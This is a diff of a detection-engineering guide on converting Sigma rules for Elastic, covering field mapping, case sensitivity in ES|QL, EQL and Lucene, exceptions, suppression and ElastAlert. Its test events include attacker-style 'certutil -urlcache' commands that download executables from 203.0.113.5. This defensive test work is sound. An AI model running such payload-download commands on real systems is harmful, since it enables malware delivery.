@@ -1,21 +1,22 @@
 ---
 icon: elastic
 title: Elastic
-description: ES|QL, EQL and Lucene, the ECS fields and data streams behind them, and where to run the rules.
-badges: ["windows / process_creation", "windows / security", "elastalert"]
+description: ES|QL, EQL and Lucene on ECS data, hunting, rule schedules, exceptions, and where to run the rules.
+badges: ["windows / process_creation", "windows / security", "look-back", "exceptions", "elastalert"]
 ---
 
 In Elastic, Windows data arrives under ECS (Elastic Common Schema) names in one data stream per integration, rules come in three query languages, and they run in Kibana's detection engine or ElastAlert 2. Each choice changes what a converted Sigma rule matches.
 
 > [!TIP] Do this
 > 1. Convert with the `ecs_windows` pipeline and replace `from *` with your data streams in a pipeline.
-> 2. Pick the language by job: EQL for string matching and sequences, ES|QL for counts.
-> 3. Ship rules to Kibana with `sigma convert -t esql -p ecs_windows -f siem_rule_ndjson rules/ -o rules.ndjson`, fix the schedule as [tuning](/docs/elastic/tuning#interval-and-look-back) describes, and import the file with the [rules API](#converted-rule-fixes).
-> 4. Pin pySigma-backend-elasticsearch 2.3.0 or later, and lowercase fields yourself in any ES|QL you edit by hand.
+> 2. Pick the language by job: EQL for string matching and sequences, ES|QL for counts and hunts.
+> 3. Pin pySigma-backend-elasticsearch 2.3.0 or later, and use `.caseless` fields for Lucene and KQL rules on Elastic Defend data.
+> 4. Convert with `-O loopback_time=4`, set `timestamp_override` to `event.ingested`, and import with the [rules API](#converted-rule-fixes).
+> 5. Keep lasting exclusions in Sigma filters, suppress noisy but correct rules on `host.name` and `user.name`, and mark `low` rules as building blocks.
 
 ## ECS fields
 
-Elastic Agent stores Windows data under [Elastic Common Schema](https://www.elastic.co/docs/reference/ecs) names rather than the Sysmon and Security log names that Sigma rules use, so every conversion needs the `ecs_windows` pipeline to rename the fields. The common process fields map one to one.
+Elastic Agent stores Windows data under [Elastic Common Schema](https://www.elastic.co/docs/reference/ecs) names, so every conversion needs the `ecs_windows` pipeline. The common process fields map one to one.
 
 | Sigma | ECS |
 |---|---|
@@ -25,7 +26,7 @@ Elastic Agent stores Windows data under [Elastic Common Schema](https://www.elas
 | `ParentImage` | `process.parent.executable` |
 | `EventID` (Security) | `event.code` |
 
-Security log fields without an ECS name are where hand edits go wrong. `LogonType` stays under `winlog.event_data` and compares as the string `"3"`, while the System integration also writes a readable name to `winlog.logon.type` (`Network`, `NewCredentials`), which Elastic's own rules query. Pick one of the two per rule and stick to it. `event.code` is a string as well, so keep the quotes in `event.code=="4625"` when you edit by hand, or ES|QL rejects the comparison.
+Hand edits go wrong on Security log fields without an ECS name. `LogonType` stays under `winlog.event_data` as the string `"3"`, while the System integration also writes a readable `winlog.logon.type` (`Network`, `NewCredentials`), which Elastic's own rules query. Pick one per rule. `event.code` is a string too, so keep the quotes in `event.code=="4625"` or ES|QL rejects the comparison.
 
 ## Data streams
 
@@ -70,38 +71,51 @@ Add one postprocessing step per [log source](/docs/sources) category, using the 
 | Elastic Defend | `logs-endpoint.events.process-*` | `windows / process_creation` |
 
 > [!WARNING] Overlaps and gaps
-> Sysmon and Elastic Defend both write process starts with the same ECS fields, so a host running both alerts twice. Choose one stream per group of hosts and say so in the pipeline. Security events from Windows Event Forwarding land in `logs-windows.forwarded-*`, so a pipeline that names only `logs-system.security-*` misses every forwarded host.
+> A host running both Sysmon and Elastic Defend alerts twice, so pick one stream per group of hosts in the pipeline. Security events from Windows Event Forwarding go to `logs-windows.forwarded-*`, so a pipeline that names only `logs-system.security-*` misses every forwarded host.
 
 ## Three query languages
 
-The certutil rule below converts to ES|QL, EQL and Lucene. Compare how each writes the `contains` match.
+The certutil rule below converts to ES|QL, EQL and Lucene, and a fourth time to ES|QL with the Elastic Defend pipeline. Sigma promises that `contains` ignores case, so the uppercase test event is the one each output has to catch.
 
-```sigma live targets="esql@ecs_windows,eql@ecs_windows,lucene@ecs_windows"
+```sigma live targets="esql@ecs_windows,eql@ecs_windows,lucene@ecs_windows,esql@ecs_windows+ecs_windows_elastic_defend" focus="7-9"
 title: Certutil download
 logsource:
   product: windows
   category: process_creation
 detection:
-  img:
-    - Image|endswith: '\certutil.exe'
-    - OriginalFileName: CertUtil.exe
-  cli:
-    CommandLine|contains|windash: '-urlcache'
-  condition: img and cli
+  selection:
+    Image|endswith: '\certutil.exe'
+    CommandLine|contains: '-urlcache'
+  condition: selection
+```
+```json events
+[
+  {"_expect": true, "_note": "An attacker downloads a payload with certutil typed in lowercase", "Image": "C:\\Windows\\System32\\certutil.exe", "CommandLine": "certutil -urlcache -f http://203.0.113.5/a.exe a.exe"},
+  {"_expect": true, "_note": "An attacker downloads a payload with certutil typed in uppercase", "Image": "C:\\WINDOWS\\SYSTEM32\\CERTUTIL.EXE", "CommandLine": "CERTUTIL -URLCACHE -F http://203.0.113.5/a.exe a.exe"}
+]
 ```
 
-Sigma promises that `contains` ignores case, and only some of the Elastic languages keep that promise on their own.
+Both events pass in the test engine, which follows Sigma, but the converted queries differ.
 
 | Language | Use it for | Case-insensitive `contains` |
 |---|---|---|
-| ES\|QL | Stats, hunting, rare values | Yes from backend 2.3.0, which wraps fields in `to_lower`. `re` stays case-sensitive unless you add `\|i`. |
-| EQL | Sequences (`sequence by host.id`) | Yes. The backend emits `like~`. |
+| ES\|QL | Stats, hunting, rare values | Yes from backend 2.3.0, which wraps fields in `to_lower` and lowers the value. `re` stays case-sensitive unless you add `\|i`. |
+| EQL | Sequences (`sequence by host.id`) | Yes, with `:` and `like~`. |
 | Lucene / KQL | Discover, dashboards, simple rules | Depends on the field's mapping. |
 
-Pin the backend version in CI and keep an uppercase event in your tests, so a regression fails the build, as the [CI engines job](/docs/ci#run-it-in-the-siem) does in a real Elasticsearch. If you edit converted ES|QL by hand, keep the `to_lower` calls and write values in lowercase. [Case sensitivity](/docs/elastic/tuning#case-sensitivity) covers Lucene, the `.caseless` fields and the 2.3.0 change.
+Pin the backend version in CI and keep an uppercase event in your tests, so a regression fails the build, as the [CI engines job](/docs/ci#run-it-in-the-siem) does in a real Elasticsearch. If you edit converted ES|QL by hand, keep the `to_lower` calls and write values in lowercase.
 
-> [!FIELD] Elastic detection-rules, 2026
-> In December 2026, 87 rule files in [elastic/detection-rules](https://github.com/elastic/detection-rules) call `TO_LOWER` before they compare strings, for example `EVAL cmdline_lower = TO_LOWER(process.command_line)`. Hand-written ES|QL needs the step that 2.3.0 now adds for you.
+> [!FIELD] SigmaHQ, 2026
+> [pySigma-backend-elasticsearch 2.3.0](https://pypi.org/project/pysigma-backend-elasticsearch/2.3.0/), released on 17 December 2026, made ES|QL output case-insensitive. Rules converted with 2.2.1 or earlier still compare raw fields, so reconvert and redeploy them. In [elastic/detection-rules](https://github.com/elastic/detection-rules), 87 hand-written rules call `TO_LOWER` for the same reason.
+
+## Case sensitivity
+
+Elasticsearch follows the field's mapping. A `keyword` field compares exact bytes, and a `wildcard` field, which Elastic Defend uses for `process.command_line`, is case-sensitive unless the query asks otherwise. So the Lucene output above would miss the uppercase event in a real cluster. ES|QL [`LIKE` and `RLIKE`](https://github.com/elastic/elasticsearch/blob/main/docs/reference/query-languages/esql/functions-operators/operators.md) treat even a `text` field as `keyword`, so the backend lowers both sides there.
+
+The fourth target adds the `ecs_windows_elastic_defend` [pipeline](/docs/pipelines), which moves `process.executable` and the parent fields to their `.caseless` subfields. These are `keyword` fields with a `lowercase` normalizer, which Elasticsearch [applies](https://github.com/elastic/elasticsearch/blob/main/docs/reference/elasticsearch/mapping-reference/normalizer.md) to the search term in Lucene and KQL queries, so use them in those rules.
+
+> [!WARNING] `.caseless` stops at 1,024 characters
+> In the [Elastic Defend mapping](https://github.com/elastic/endpoint-package/blob/main/package/endpoint/data_stream/process/fields/fields.yml), `process.command_line.caseless` has `ignore_above: 1024`. A longer command line is stored in the main field but not in `.caseless`, so a query on `.caseless` doesn't see it. Encoded PowerShell often runs past that length.
 
 ## Rule types
 
@@ -116,9 +130,9 @@ Decide the Kibana rule type first, as a query written for one type rarely moves 
 | A value seen for the first time | New terms | No Sigma equivalent |
 
 > [!TIP] Turn a noisy Sigma rule into a new terms rule
-> "No Sigma equivalent" doesn't mean you can't reuse the rule. Convert it to `lucene`, paste the query into a new terms rule, and set `new_terms_fields` to `["host.id", "user.name"]` with `history_window_start: now-30d`. A certutil rule that fires daily then alerts only when a user runs it on a host where they haven't in the past 30 days. Elastic's [new terms guide](https://github.com/elastic/docs-content/blob/main/solutions/security/detect-and-alert/new-terms.md) allows up to three fields, evaluates at most 100 value combinations per document, and warns against absolute dates, as the range then grows on every run. Keep high-cardinality fields such as `process.command_line` out of the list, or every event looks new.
+> Convert the rule to `lucene`, paste the query into a new terms rule, and set `new_terms_fields` to `["host.id", "user.name"]` with `history_window_start: now-30d`. A certutil rule that fires daily then alerts only when a user runs it on a host for the first time in 30 days. The [new terms guide](https://github.com/elastic/docs-content/blob/main/solutions/security/detect-and-alert/new-terms.md) allows up to three fields and warns against absolute dates. Keep high-cardinality fields such as `process.command_line` out, or every event looks new.
 
-EQL sequences are the type most missed on other platforms, because they catch behaviour whose strings you cannot predict. Five failed logons followed by a success takes three lines.
+EQL sequences catch behaviour whose strings you can't predict. Five failed logons followed by a success takes three lines.
 
 ```eql [EQL: failed logons, then a success]
 sequence by user.name with maxspan=10m
@@ -201,7 +215,7 @@ level: medium
 ]
 ```
 
-The three targets count in different ways, and the differences decide which one you deploy.
+The three targets count in different ways.
 
 | Target | Output | Catch |
 |---|---|---|
@@ -209,20 +223,54 @@ The three targets count in different ways, and the differences decide which one 
 | `esql` | Fixed ten-minute buckets with `date_trunc` | 12 failures at 10:08 and 8 at 10:11 do not reach 20 |
 | `eql` | `sequence by source.ip` with `runs=20` | EQL [limits](https://github.com/elastic/elasticsearch/blob/main/docs/reference/query-languages/eql/eql-syntax.md) `runs` to 100 |
 
+## Hunting with ES|QL
+
+Hunt in Discover's ES|QL mode by stacking a behaviour on the field that should be boring and reading the rarest values. This hand-written query finds unusual parents of `certutil.exe` over two weeks. Parents on one or two hosts are leads, and the common ones are candidate exclusions. Once you have a lead, Timeline's [Correlation tab](https://github.com/elastic/docs-content/blob/main/solutions/security/investigate/timeline.md) runs EQL sequences next to the investigation's alerts.
+
+```esql [ES|QL: rare certutil parents (hand-written)]
+from logs-endpoint.events.process-*, logs-windows.sysmon_operational-*
+| where @timestamp > now() - 14 days
+  and event.action in ("start", "Process creation")
+  and to_lower(process.name) == "certutil.exe"
+| stats runs = count(*), hosts = count_distinct(host.id) by process.parent.executable
+| where hosts <= 2
+| sort runs asc
+```
+
+Elastic's own [hunts](https://github.com/elastic/detection-rules/tree/main/hunting) mostly use this shape. When a hunt finds a pattern you want an alert for, write it as a Sigma rule rather than saving the ES|QL, so it gets test events, a filter file and every backend.
+
+## Interval and look-back
+
+A rule that **Runs every** 5 minutes with 1 minute of **Additional look-back time** searches the last 6 minutes on each run, and the overlap doesn't produce duplicate alerts. Look-back covers a rule that starts late, but not an agent that was offline for 20 minutes, whose events arrive with an old `@timestamp`. For those [late events](/docs/principles/source-health#late-events), set a **timestamp override** on `event.ingested`.
+
+| Situation | What goes wrong | Fix |
+|---|---|---|
+| Rule runs 3 minutes late | Events in the gap are skipped | Look-back at least as long as typical delays |
+| Agent offline for 20 minutes | Events arrive with old timestamps | Timestamp override on `event.ingested` |
+| Kibana down for an hour | Every rule has a gap | [Fill rule gaps](https://github.com/elastic/docs-content/blob/main/solutions/security/detect-and-alert/fill-rule-gaps.md) manually or automatically |
+| Aggregating ES\|QL with long look-back | Overlap is counted twice | Keep look-back short, or suppress by the `BY` fields |
+
+In [elastic/detection-rules](https://github.com/elastic/detection-rules/tree/main/rules/windows), 486 of the 505 Windows rules search `now-9m` on a 5 minute interval, and most also set `timestamp_override = "event.ingested"`. The converter's `siem_rule` formats default to 1 minute of look-back and no override, so set the schedule with backend options and add the override in the deployment step that sets your index patterns.
+
+```bash
+sigma convert -t esql -p ecs_windows -f siem_rule_ndjson \
+  -O schedule_interval=5 -O loopback_time=4 rules/ > rules.ndjson
+```
+
+**Max alerts per run** (`max_signals`, default 100) also limits each run, capped by the Kibana setting `xpack.alerting.rules.run.alerts.max` and, in ES|QL, the query's `LIMIT`. A rule matching thousands of hosts in a worm outbreak stops at 100, so raise it for the few rules that should fire fleet-wide, such as ransomware precursors.
+
 ## Converted rule fixes
 
-Before you import a converted rule, compare it with Elastic's [prebuilt rules](https://github.com/elastic/detection-rules), which handle edge cases the converter leaves to you. These are the habits worth copying from them.
+Elastic's [prebuilt rules](https://github.com/elastic/detection-rules) handle edge cases the converter leaves to you, so copy these habits before import.
 
-| Habit | Why |
+| Habit | Reason |
 |---|---|
-| Set `timestamp_override = "event.ingested"` and `from: now-9m` on a 5 minute interval | The `siem_rule` default of 1 minute of look-back misses [late events](/docs/late-events). See [interval and look-back](/docs/elastic/tuning#interval-and-look-back) |
-| Keep `_id` in ES\|QL rules | Elastic deduplicates alerts by `_id`. `KEEP` or `DROP` without it can alert twice. Stack 9.4 adds `METADATA _id` at run time, while 9.3 and earlier need it in your `FROM` |
+| Keep `_id` in ES\|QL rules | Elastic deduplicates alerts by `_id`. `KEEP` or `DROP` without it can alert twice. Stack 9.4 adds `METADATA _id` at run time, while 9.3 and earlier need it in your `FROM`. `STATS ... BY` queries can't be deduplicated this way |
 | Use `:`, `in~`, `like~` and `regex~` in hand-written EQL | They ignore case |
 | List spellings in KQL, as in `process.name:(CMD.EXE or Cmd.exe or cmd.exe)` | Keyword fields compare with case |
 | Use triple-quoted strings for paths in ES\|QL `LIKE` | Backslash escapes both the pattern and the string literal |
-| Prefer [alert suppression](/docs/elastic/tuning#alert-suppression) to exceptions | It keeps one alert with a count. On Basic, use a narrow Sigma filter |
 
-Once the file holds the fixes, the detection engine's import endpoint loads it. The command below follows Kibana's own [import script](https://github.com/elastic/kibana/blob/main/x-pack/solutions/security/plugins/security_solution/server/lib/detection_engine/scripts/import_rules.sh), and `overwrite=true` replaces rules that share a `rule_id`, so your CI job can run it on every merge.
+This command, from Kibana's own [import script](https://github.com/elastic/kibana/blob/main/x-pack/solutions/security/plugins/security_solution/server/lib/detection_engine/scripts/import_rules.sh), loads the file. `overwrite=true` replaces rules that share a `rule_id`, so CI can run it on every merge.
 
 ```bash
 curl -u "$KIBANA_USER:$KIBANA_PASSWORD" -H 'kbn-xsrf: true' -H 'elastic-api-version: 2023-10-31' \
@@ -230,22 +278,127 @@ curl -u "$KIBANA_USER:$KIBANA_PASSWORD" -H 'kbn-xsrf: true' -H 'elastic-api-vers
   --form file=@rules.ndjson
 ```
 
+## Exceptions or Sigma filters
+
+Elastic [exceptions](https://github.com/elastic/docs-content/blob/main/solutions/security/detect-and-alert/add-manage-exceptions.md) live in Kibana, attached to a rule or a shared list, while Sigma [filters](/docs/pipelines/filters) live in Git and are merged into the query at conversion, so a reimport keeps them.
+
+| | Elastic exception | Sigma filter |
+|---|---|---|
+| Stored in | Kibana | Git, next to the rules |
+| Case | Case-sensitive | Ignores case, like any Sigma value |
+| Wildcards | `matches` operator, on `keyword`, `text` or `wildcard` fields | `endswith`, `contains` and other modifiers |
+| Visible in the query | No | Yes, as a `NOT (...)` clause |
+
+In EQL rules, an exception is checked against every event in a sequence, so excluding one step disables the whole sequence for that value. In ES|QL rules, exceptions can't refer to fields created with `EVAL`. Treat exceptions as an inbox. Analysts add them during triage, and a weekly review moves the lasting ones into Sigma filters.
+
+> [!TIP] Exclude by signer with a nested condition
+> On Elastic Defend data, `process.Ext.code_signature` is an array, and Elastic lists it among the fields that need **Add nested condition**. As two flat conditions, `subject_name` and `trusted: true` can match different entries, so a file with your vendor's name on an untrusted signature next to another trusted one is excluded. Nest both, and do the same for the `process.parent`, `dll` and `file` variants.
+
+### A filter that is too broad
+
+This filter excludes a deployment agent that runs certutil, checking only the end of the parent path. Before reading on, try to tighten the filter so the third event alerts.
+
+```sigma live tutorial targets="esql@ecs_windows,lucene@ecs_windows,eql@ecs_windows" focus="2"
+title: Certutil download
+id: 2f8e6c1a-9b3d-4e7f-a5c2-1d0b9e8f7a6c
+logsource:
+  product: windows
+  category: process_creation
+detection:
+  img:
+    - Image|endswith: '\certutil.exe'
+    - OriginalFileName: CertUtil.exe
+  cli:
+    CommandLine|contains|windash: '-urlcache'
+  condition: img and cli
+level: high
+```
+```json events
+[
+  {"_expect": true, "_note": "An attacker in jsmith's cmd shell downloads a payload with certutil", "Image": "C:\\Windows\\System32\\certutil.exe", "OriginalFileName": "CertUtil.exe", "ParentImage": "C:\\Windows\\System32\\cmd.exe", "User": "CONTOSO\\jsmith", "CommandLine": "certutil -urlcache -f http://203.0.113.5/a.exe a.exe"},
+  {"_expect": false, "_note": "The deploy agent runs certutil as SYSTEM to fetch an internal package", "Image": "C:\\Windows\\System32\\certutil.exe", "OriginalFileName": "CertUtil.exe", "ParentImage": "C:\\Program Files\\Contoso\\Deploy\\deploy-agent.exe", "User": "NT AUTHORITY\\SYSTEM", "CommandLine": "certutil -urlcache -f http://deploy.contoso.com/pkg.msi pkg.msi"},
+  {"_expect": true, "_note": "An attacker runs certutil from a fake deploy-agent.exe in the Public folder", "Image": "C:\\Windows\\System32\\certutil.exe", "OriginalFileName": "CertUtil.exe", "ParentImage": "C:\\Users\\Public\\deploy-agent.exe", "User": "CONTOSO\\jsmith", "CommandLine": "certutil -urlcache -f http://203.0.113.5/b.exe b.exe"}
+]
+```
+```yaml filter focus="8"
+title: Deployment agent downloads
+logsource:
+  product: windows
+  category: process_creation
+filter:
+  rules:
+    - 2f8e6c1a-9b3d-4e7f-a5c2-1d0b9e8f7a6c # Certutil download
+  selection:
+    ParentImage|endswith: '\deploy-agent.exe'
+  condition: not selection
+```
+
+Anyone who can write a file can name it `deploy-agent.exe`, and `endswith` can't tell `C:\Users\Public` from `C:\Program Files`. In Elastic the same mistake shows up as an exception on `process.parent.name`. Match the full path, which needs administrator rights to write to, and the account the agent runs as.
+
+```sigma live targets="esql@ecs_windows,lucene@ecs_windows,eql@ecs_windows" focus="2"
+title: Certutil download
+id: 2f8e6c1a-9b3d-4e7f-a5c2-1d0b9e8f7a6c
+logsource:
+  product: windows
+  category: process_creation
+detection:
+  img:
+    - Image|endswith: '\certutil.exe'
+    - OriginalFileName: CertUtil.exe
+  cli:
+    CommandLine|contains|windash: '-urlcache'
+  condition: img and cli
+level: high
+```
+```json events
+[
+  {"_expect": true, "_note": "An attacker in jsmith's cmd shell downloads a payload with certutil", "Image": "C:\\Windows\\System32\\certutil.exe", "OriginalFileName": "CertUtil.exe", "ParentImage": "C:\\Windows\\System32\\cmd.exe", "User": "CONTOSO\\jsmith", "CommandLine": "certutil -urlcache -f http://203.0.113.5/a.exe a.exe"},
+  {"_expect": false, "_note": "The deploy agent runs certutil as SYSTEM to fetch an internal package", "Image": "C:\\Windows\\System32\\certutil.exe", "OriginalFileName": "CertUtil.exe", "ParentImage": "C:\\Program Files\\Contoso\\Deploy\\deploy-agent.exe", "User": "NT AUTHORITY\\SYSTEM", "CommandLine": "certutil -urlcache -f http://deploy.contoso.com/pkg.msi pkg.msi"},
+  {"_expect": true, "_note": "An attacker runs certutil from a fake deploy-agent.exe in the Public folder", "Image": "C:\\Windows\\System32\\certutil.exe", "OriginalFileName": "CertUtil.exe", "ParentImage": "C:\\Users\\Public\\deploy-agent.exe", "User": "CONTOSO\\jsmith", "CommandLine": "certutil -urlcache -f http://203.0.113.5/b.exe b.exe"}
+]
+```
+```yaml filter focus="8-10"
+title: Deployment agent downloads
+logsource:
+  product: windows
+  category: process_creation
+filter:
+  rules:
+    - 2f8e6c1a-9b3d-4e7f-a5c2-1d0b9e8f7a6c # Certutil download
+  selection:
+    ParentImage: 'C:\Program Files\Contoso\Deploy\deploy-agent.exe'
+    User: 'NT AUTHORITY\SYSTEM'
+  condition: not selection
+```
+
+All three events now behave as expected. The Lucene version compares the parent path with case, so a tool that reports `C:\PROGRAM FILES\...` would slip out of the exclusion and alert. On Elastic Defend data, the `ecs_windows_elastic_defend` pipeline moves that comparison to `process.parent.executable.caseless`.
+
+## Alert suppression
+
+A script that runs every minute on one host produces 1,440 identical alerts a day. [Alert suppression](https://github.com/elastic/docs-content/blob/main/solutions/security/detect-and-alert/alert-suppression.md) groups matches by up to five fields (three before 9.2) and keeps one alert with a count per group, on each run or per time window, so prefer it to an exception for a noisy but correct rule. `host.name` and `user.name` make a sensible default for process rules. It needs a paid subscription, so on Basic use a narrow Sigma filter. Non-aggregating ES|QL rules should sort by `@timestamp` ascending so suppression still works when a run hits **Max alerts per run**.
+
+## Building block rules
+
+A [building block rule](https://github.com/elastic/docs-content/blob/main/solutions/security/detect-and-alert/about-building-block-rules.md) creates alerts that the Alerts table hides by default. They still count towards entity risk scores, and another rule can search them in `.alerts-security.alerts-*`, which is how Elastic handles weak signals. Sigma rules at `low` or `informational` level make natural building blocks. The converter doesn't set the flag, so this hand-written command adds it to every `low` rule before import.
+
+```bash
+jq -c 'if .severity == "low" then . + {building_block_type: "default"} else . end' \
+  rules.ndjson > rules.bb.ndjson
+```
+
+Keep the downstream rule in Sigma too, as a [correlation](/docs/deeper/spraying) over the base rules, so the logic that combines the signals is reviewed alongside them.
+
 ## ElastAlert or Elastic Security
 
-The last choice is which engine runs the rule. [ElastAlert 2](https://github.com/jertel/elastalert2) is an Apache 2.0 Python service that queries the cluster on a schedule and sends matches to more than 40 [alerters](https://github.com/jertel/elastalert2/blob/master/docs/source/alerts.rst). People choose it for alert routing without a paid licence, rules as YAML files in git, the `flatline` and `spike` rule types, and OpenSearch support. The original Yelp ElastAlert is [archived](https://github.com/YelpArchive/elastalert), so check which one a tutorial installs.
+[ElastAlert 2](https://github.com/jertel/elastalert2) is an Apache 2.0 Python service that queries the cluster on a schedule and sends matches to more than 40 [alerters](https://github.com/jertel/elastalert2/blob/master/docs/source/alerts.rst). People choose it for alert routing without a paid licence, YAML rules in git, the `flatline` and `spike` rule types, and OpenSearch. The original Yelp ElastAlert is [archived](https://github.com/YelpArchive/elastalert).
 
-The Elastic Security engine has more than 1,000 prebuilt rules, a triage queue, exceptions, and rule monitoring that shows [execution gaps](https://github.com/elastic/docs-content/blob/main/solutions/security/detect-and-alert/fill-rule-gaps.md). It runs EQL sequences and ES|QL `STATS`, which ElastAlert does not. ElastAlert is one more service to run, and its [FAQ](https://github.com/jertel/elastalert2/blob/master/docs/source/recipes/faq.rst) warns that an Elasticsearch 8 upgrade means recreating its writeback indices.
+Elastic Security has more than 1,000 prebuilt rules, a triage queue and gap monitoring, and it runs EQL sequences and ES|QL `STATS`, which ElastAlert doesn't. ElastAlert is one more service to run, and its [FAQ](https://github.com/jertel/elastalert2/blob/master/docs/source/recipes/faq.rst) warns that an Elasticsearch 8 upgrade means recreating its writeback indices. Prebuilt rules work on Basic, but [rule actions](https://github.com/elastic/docs-content/blob/main/solutions/security/detect-and-alert/common-rule-settings.md) to Slack, Jira or PagerDuty, suppression and machine learning rules need a paid tier.
 
-Licensing drives most of the debate. Prebuilt rules work on Basic, but [rule actions](https://github.com/elastic/docs-content/blob/main/solutions/security/detect-and-alert/common-rule-settings.md) to Slack, Jira or PagerDuty, alert suppression and machine learning rules need a paid tier. Check the subscription matrix for your exact version and deployment type.
-
-> [!FIELD] CISA Logging Made Easy, 2025
-> CISA's free [Logging Made Easy](https://github.com/cisagov/lme-docs/blob/main/docs/integrations/elastalert.md) keeps detection in Kibana and uses ElastAlert 2 only to watch `.alerts-security.alerts-*` and send notifications, because Elastic needs a paid licence to send security alerts to Slack, Teams or email.
-
-On Elastic's own stack, run detections in Elastic Security on any tier, import `siem_rule_ndjson`, keep Sigma in git, and keep exclusions in [Sigma filters](/docs/pipelines/filters) so they survive a reimport. On the free tier, add ElastAlert 2 as a notifier on the alerts index, as CISA does. Use ElastAlert 2 as the engine only on OpenSearch, on a platform built on it such as [Security Onion](https://github.com/Security-Onion-Solutions/securityonion-docs/blob/master/elastalert.rst), or when you need `flatline` or `spike`. Generate those rules from Sigma so you can move again.
+On Elastic's own stack, run detections in Elastic Security and, on the free tier, add ElastAlert 2 as a notifier on `.alerts-security.alerts-*`, as CISA's [Logging Made Easy](https://github.com/cisagov/lme-docs/blob/main/docs/integrations/elastalert.md) does. Use ElastAlert 2 as the engine only on OpenSearch, on a platform built on it such as [Security Onion](https://github.com/Security-Onion-Solutions/securityonion-docs/blob/master/elastalert.rst), or for `flatline` and `spike`, and generate those rules from Sigma so you can move again.
 
 ## Converting for ElastAlert
 
-The ElastAlert backend lives inside [pySigma-backend-elasticsearch](https://github.com/SigmaHQ/pySigma-backend-elasticsearch) as the `elastalert` target, next to the Kibana formats. Of those, `siem_rule_ndjson` is the one the Kibana importer accepts.
+The `elastalert` target lives inside [pySigma-backend-elasticsearch](https://github.com/SigmaHQ/pySigma-backend-elasticsearch), next to the Kibana formats.
 
 | Target | Formats in backend 2.3.0 |
 |---|---|
@@ -254,7 +407,7 @@ The ElastAlert backend lives inside [pySigma-backend-elasticsearch](https://gith
 | `esql` | `default`, `kibana_ndjson`, `siem_rule`, `siem_rule_ndjson` |
 | `elastalert` | `default` (one ElastAlert rule per Sigma rule) |
 
-`ecs_windows` is not marked for `elastalert`, so `sigma-cli` needs `--disable-pipeline-check`. The pipeline still works, because the ElastAlert backend builds on the Lucene one. Here is the certutil rule converted with `sigma-cli` 4.2.0 and backend 2.3.0.
+`ecs_windows` isn't marked for `elastalert`, so `sigma-cli` needs `--disable-pipeline-check`, but it works because the ElastAlert backend builds on the Lucene one. Here is the certutil rule from `sigma-cli` 4.2.0 and backend 2.3.0.
 
 ```bash
 sigma convert -t elastalert -p ecs_windows --disable-pipeline-check rules/certutil_download.yml
@@ -274,9 +427,9 @@ priority: 3
 type: any
 ```
 
-The output is the query part of a rule. ElastAlert 2 [requires](https://github.com/jertel/elastalert2/blob/master/docs/source/ruletypes.rst) an `alert` setting, and the backend writes none. Add `alert`, a real `index` list, and `query_key` with `realert` for per-host suppression in a deployment step. The Lucene `query_string` is case-sensitive on `keyword` fields, so `*\-urlcache*` misses `-URLCACHE`. The [tuning page](/docs/elastic/tuning) covers `.caseless` subfields.
+ElastAlert 2 [requires](https://github.com/jertel/elastalert2/blob/master/docs/source/ruletypes.rst) an `alert` setting, which the backend doesn't write, so add `alert`, a real `index` list, and `query_key` with `realert` for per-host suppression in a deployment step. The `query_string` has the Lucene [case problem](#case-sensitivity), so `*\-urlcache*` misses `-URLCACHE`.
 
-The failed logon correlation becomes a native `frequency` rule, which is one of the better arguments for the target.
+The failed logon correlation becomes a native `frequency` rule.
 
 ```yaml [sigma-cli output, elastalert target]
 description: ''
@@ -308,9 +461,20 @@ The backend supports `event_count` and `value_count` correlations over one base 
 - [Elastic Agent: System integration](https://www.elastic.co/docs/reference/integrations/system)
 - [Data stream naming scheme](https://www.elastic.co/docs/reference/fleet/data-streams)
 - [Elastic: Choose the right rule type](https://github.com/elastic/docs-content/blob/main/solutions/security/detect-and-alert/choose-the-right-rule-type.md)
-- [Elastic: Alert suppression](https://github.com/elastic/docs-content/blob/main/solutions/security/detect-and-alert/alert-suppression.md)
 - [Elastic: Common rule settings](https://github.com/elastic/docs-content/blob/main/solutions/security/detect-and-alert/common-rule-settings.md)
+- [Elastic: Fill rule execution gaps](https://github.com/elastic/docs-content/blob/main/solutions/security/detect-and-alert/fill-rule-gaps.md)
+- [Elastic: ES|QL rules and alert deduplication](https://github.com/elastic/docs-content/blob/main/solutions/security/detect-and-alert/esql.md)
+- [Elastic: Add and manage exceptions](https://github.com/elastic/docs-content/blob/main/solutions/security/detect-and-alert/add-manage-exceptions.md)
+- [Elastic: Create and manage value lists](https://github.com/elastic/docs-content/blob/main/solutions/security/detect-and-alert/create-manage-value-lists.md)
+- [Elastic: Alert suppression](https://github.com/elastic/docs-content/blob/main/solutions/security/detect-and-alert/alert-suppression.md)
+- [Elastic: About building block rules](https://github.com/elastic/docs-content/blob/main/solutions/security/detect-and-alert/about-building-block-rules.md)
+- [Elastic: New terms rules](https://github.com/elastic/docs-content/blob/main/solutions/security/detect-and-alert/new-terms.md)
+- [Elastic: Timeline](https://github.com/elastic/docs-content/blob/main/solutions/security/investigate/timeline.md)
+- [Elasticsearch: ES|QL operators](https://github.com/elastic/elasticsearch/blob/main/docs/reference/query-languages/esql/functions-operators/operators.md)
+- [Elasticsearch: normalizer](https://github.com/elastic/elasticsearch/blob/main/docs/reference/elasticsearch/mapping-reference/normalizer.md)
+- [Elastic Defend process field mappings](https://github.com/elastic/endpoint-package/blob/main/package/endpoint/data_stream/process/fields/fields.yml)
 - [elastic/detection-rules](https://github.com/elastic/detection-rules)
+- [elastic/detection-rules: hunting](https://github.com/elastic/detection-rules/tree/main/hunting)
 - [pySigma Elasticsearch backend](https://github.com/SigmaHQ/pySigma-backend-elasticsearch)
 - [ElastAlert 2](https://github.com/jertel/elastalert2)
 - [ElastAlert 2: Rule types and settings](https://github.com/jertel/elastalert2/blob/master/docs/source/ruletypes.rst)
@@ -318,6 +482,5 @@ The backend supports `event_count` and `value_count` correlations over one base 
 - [ElastAlert 2: FAQ](https://github.com/jertel/elastalert2/blob/master/docs/source/recipes/faq.rst)
 - [CISA Logging Made Easy: ElastAlert2 integration](https://github.com/cisagov/lme-docs/blob/main/docs/integrations/elastalert.md)
 - [Security Onion: ElastAlert](https://github.com/Security-Onion-Solutions/securityonion-docs/blob/master/elastalert.rst)
-- [Elastic: New terms rules](https://github.com/elastic/docs-content/blob/main/solutions/security/detect-and-alert/new-terms.md)
-- [Elastic: ES|QL rules and alert deduplication](https://github.com/elastic/docs-content/blob/main/solutions/security/detect-and-alert/esql.md)
 - [Elastic Security Labs: AI-assisted ES|QL detection rule creation](https://www.elastic.co/security-labs/ai-esql-detection-rule-creation)
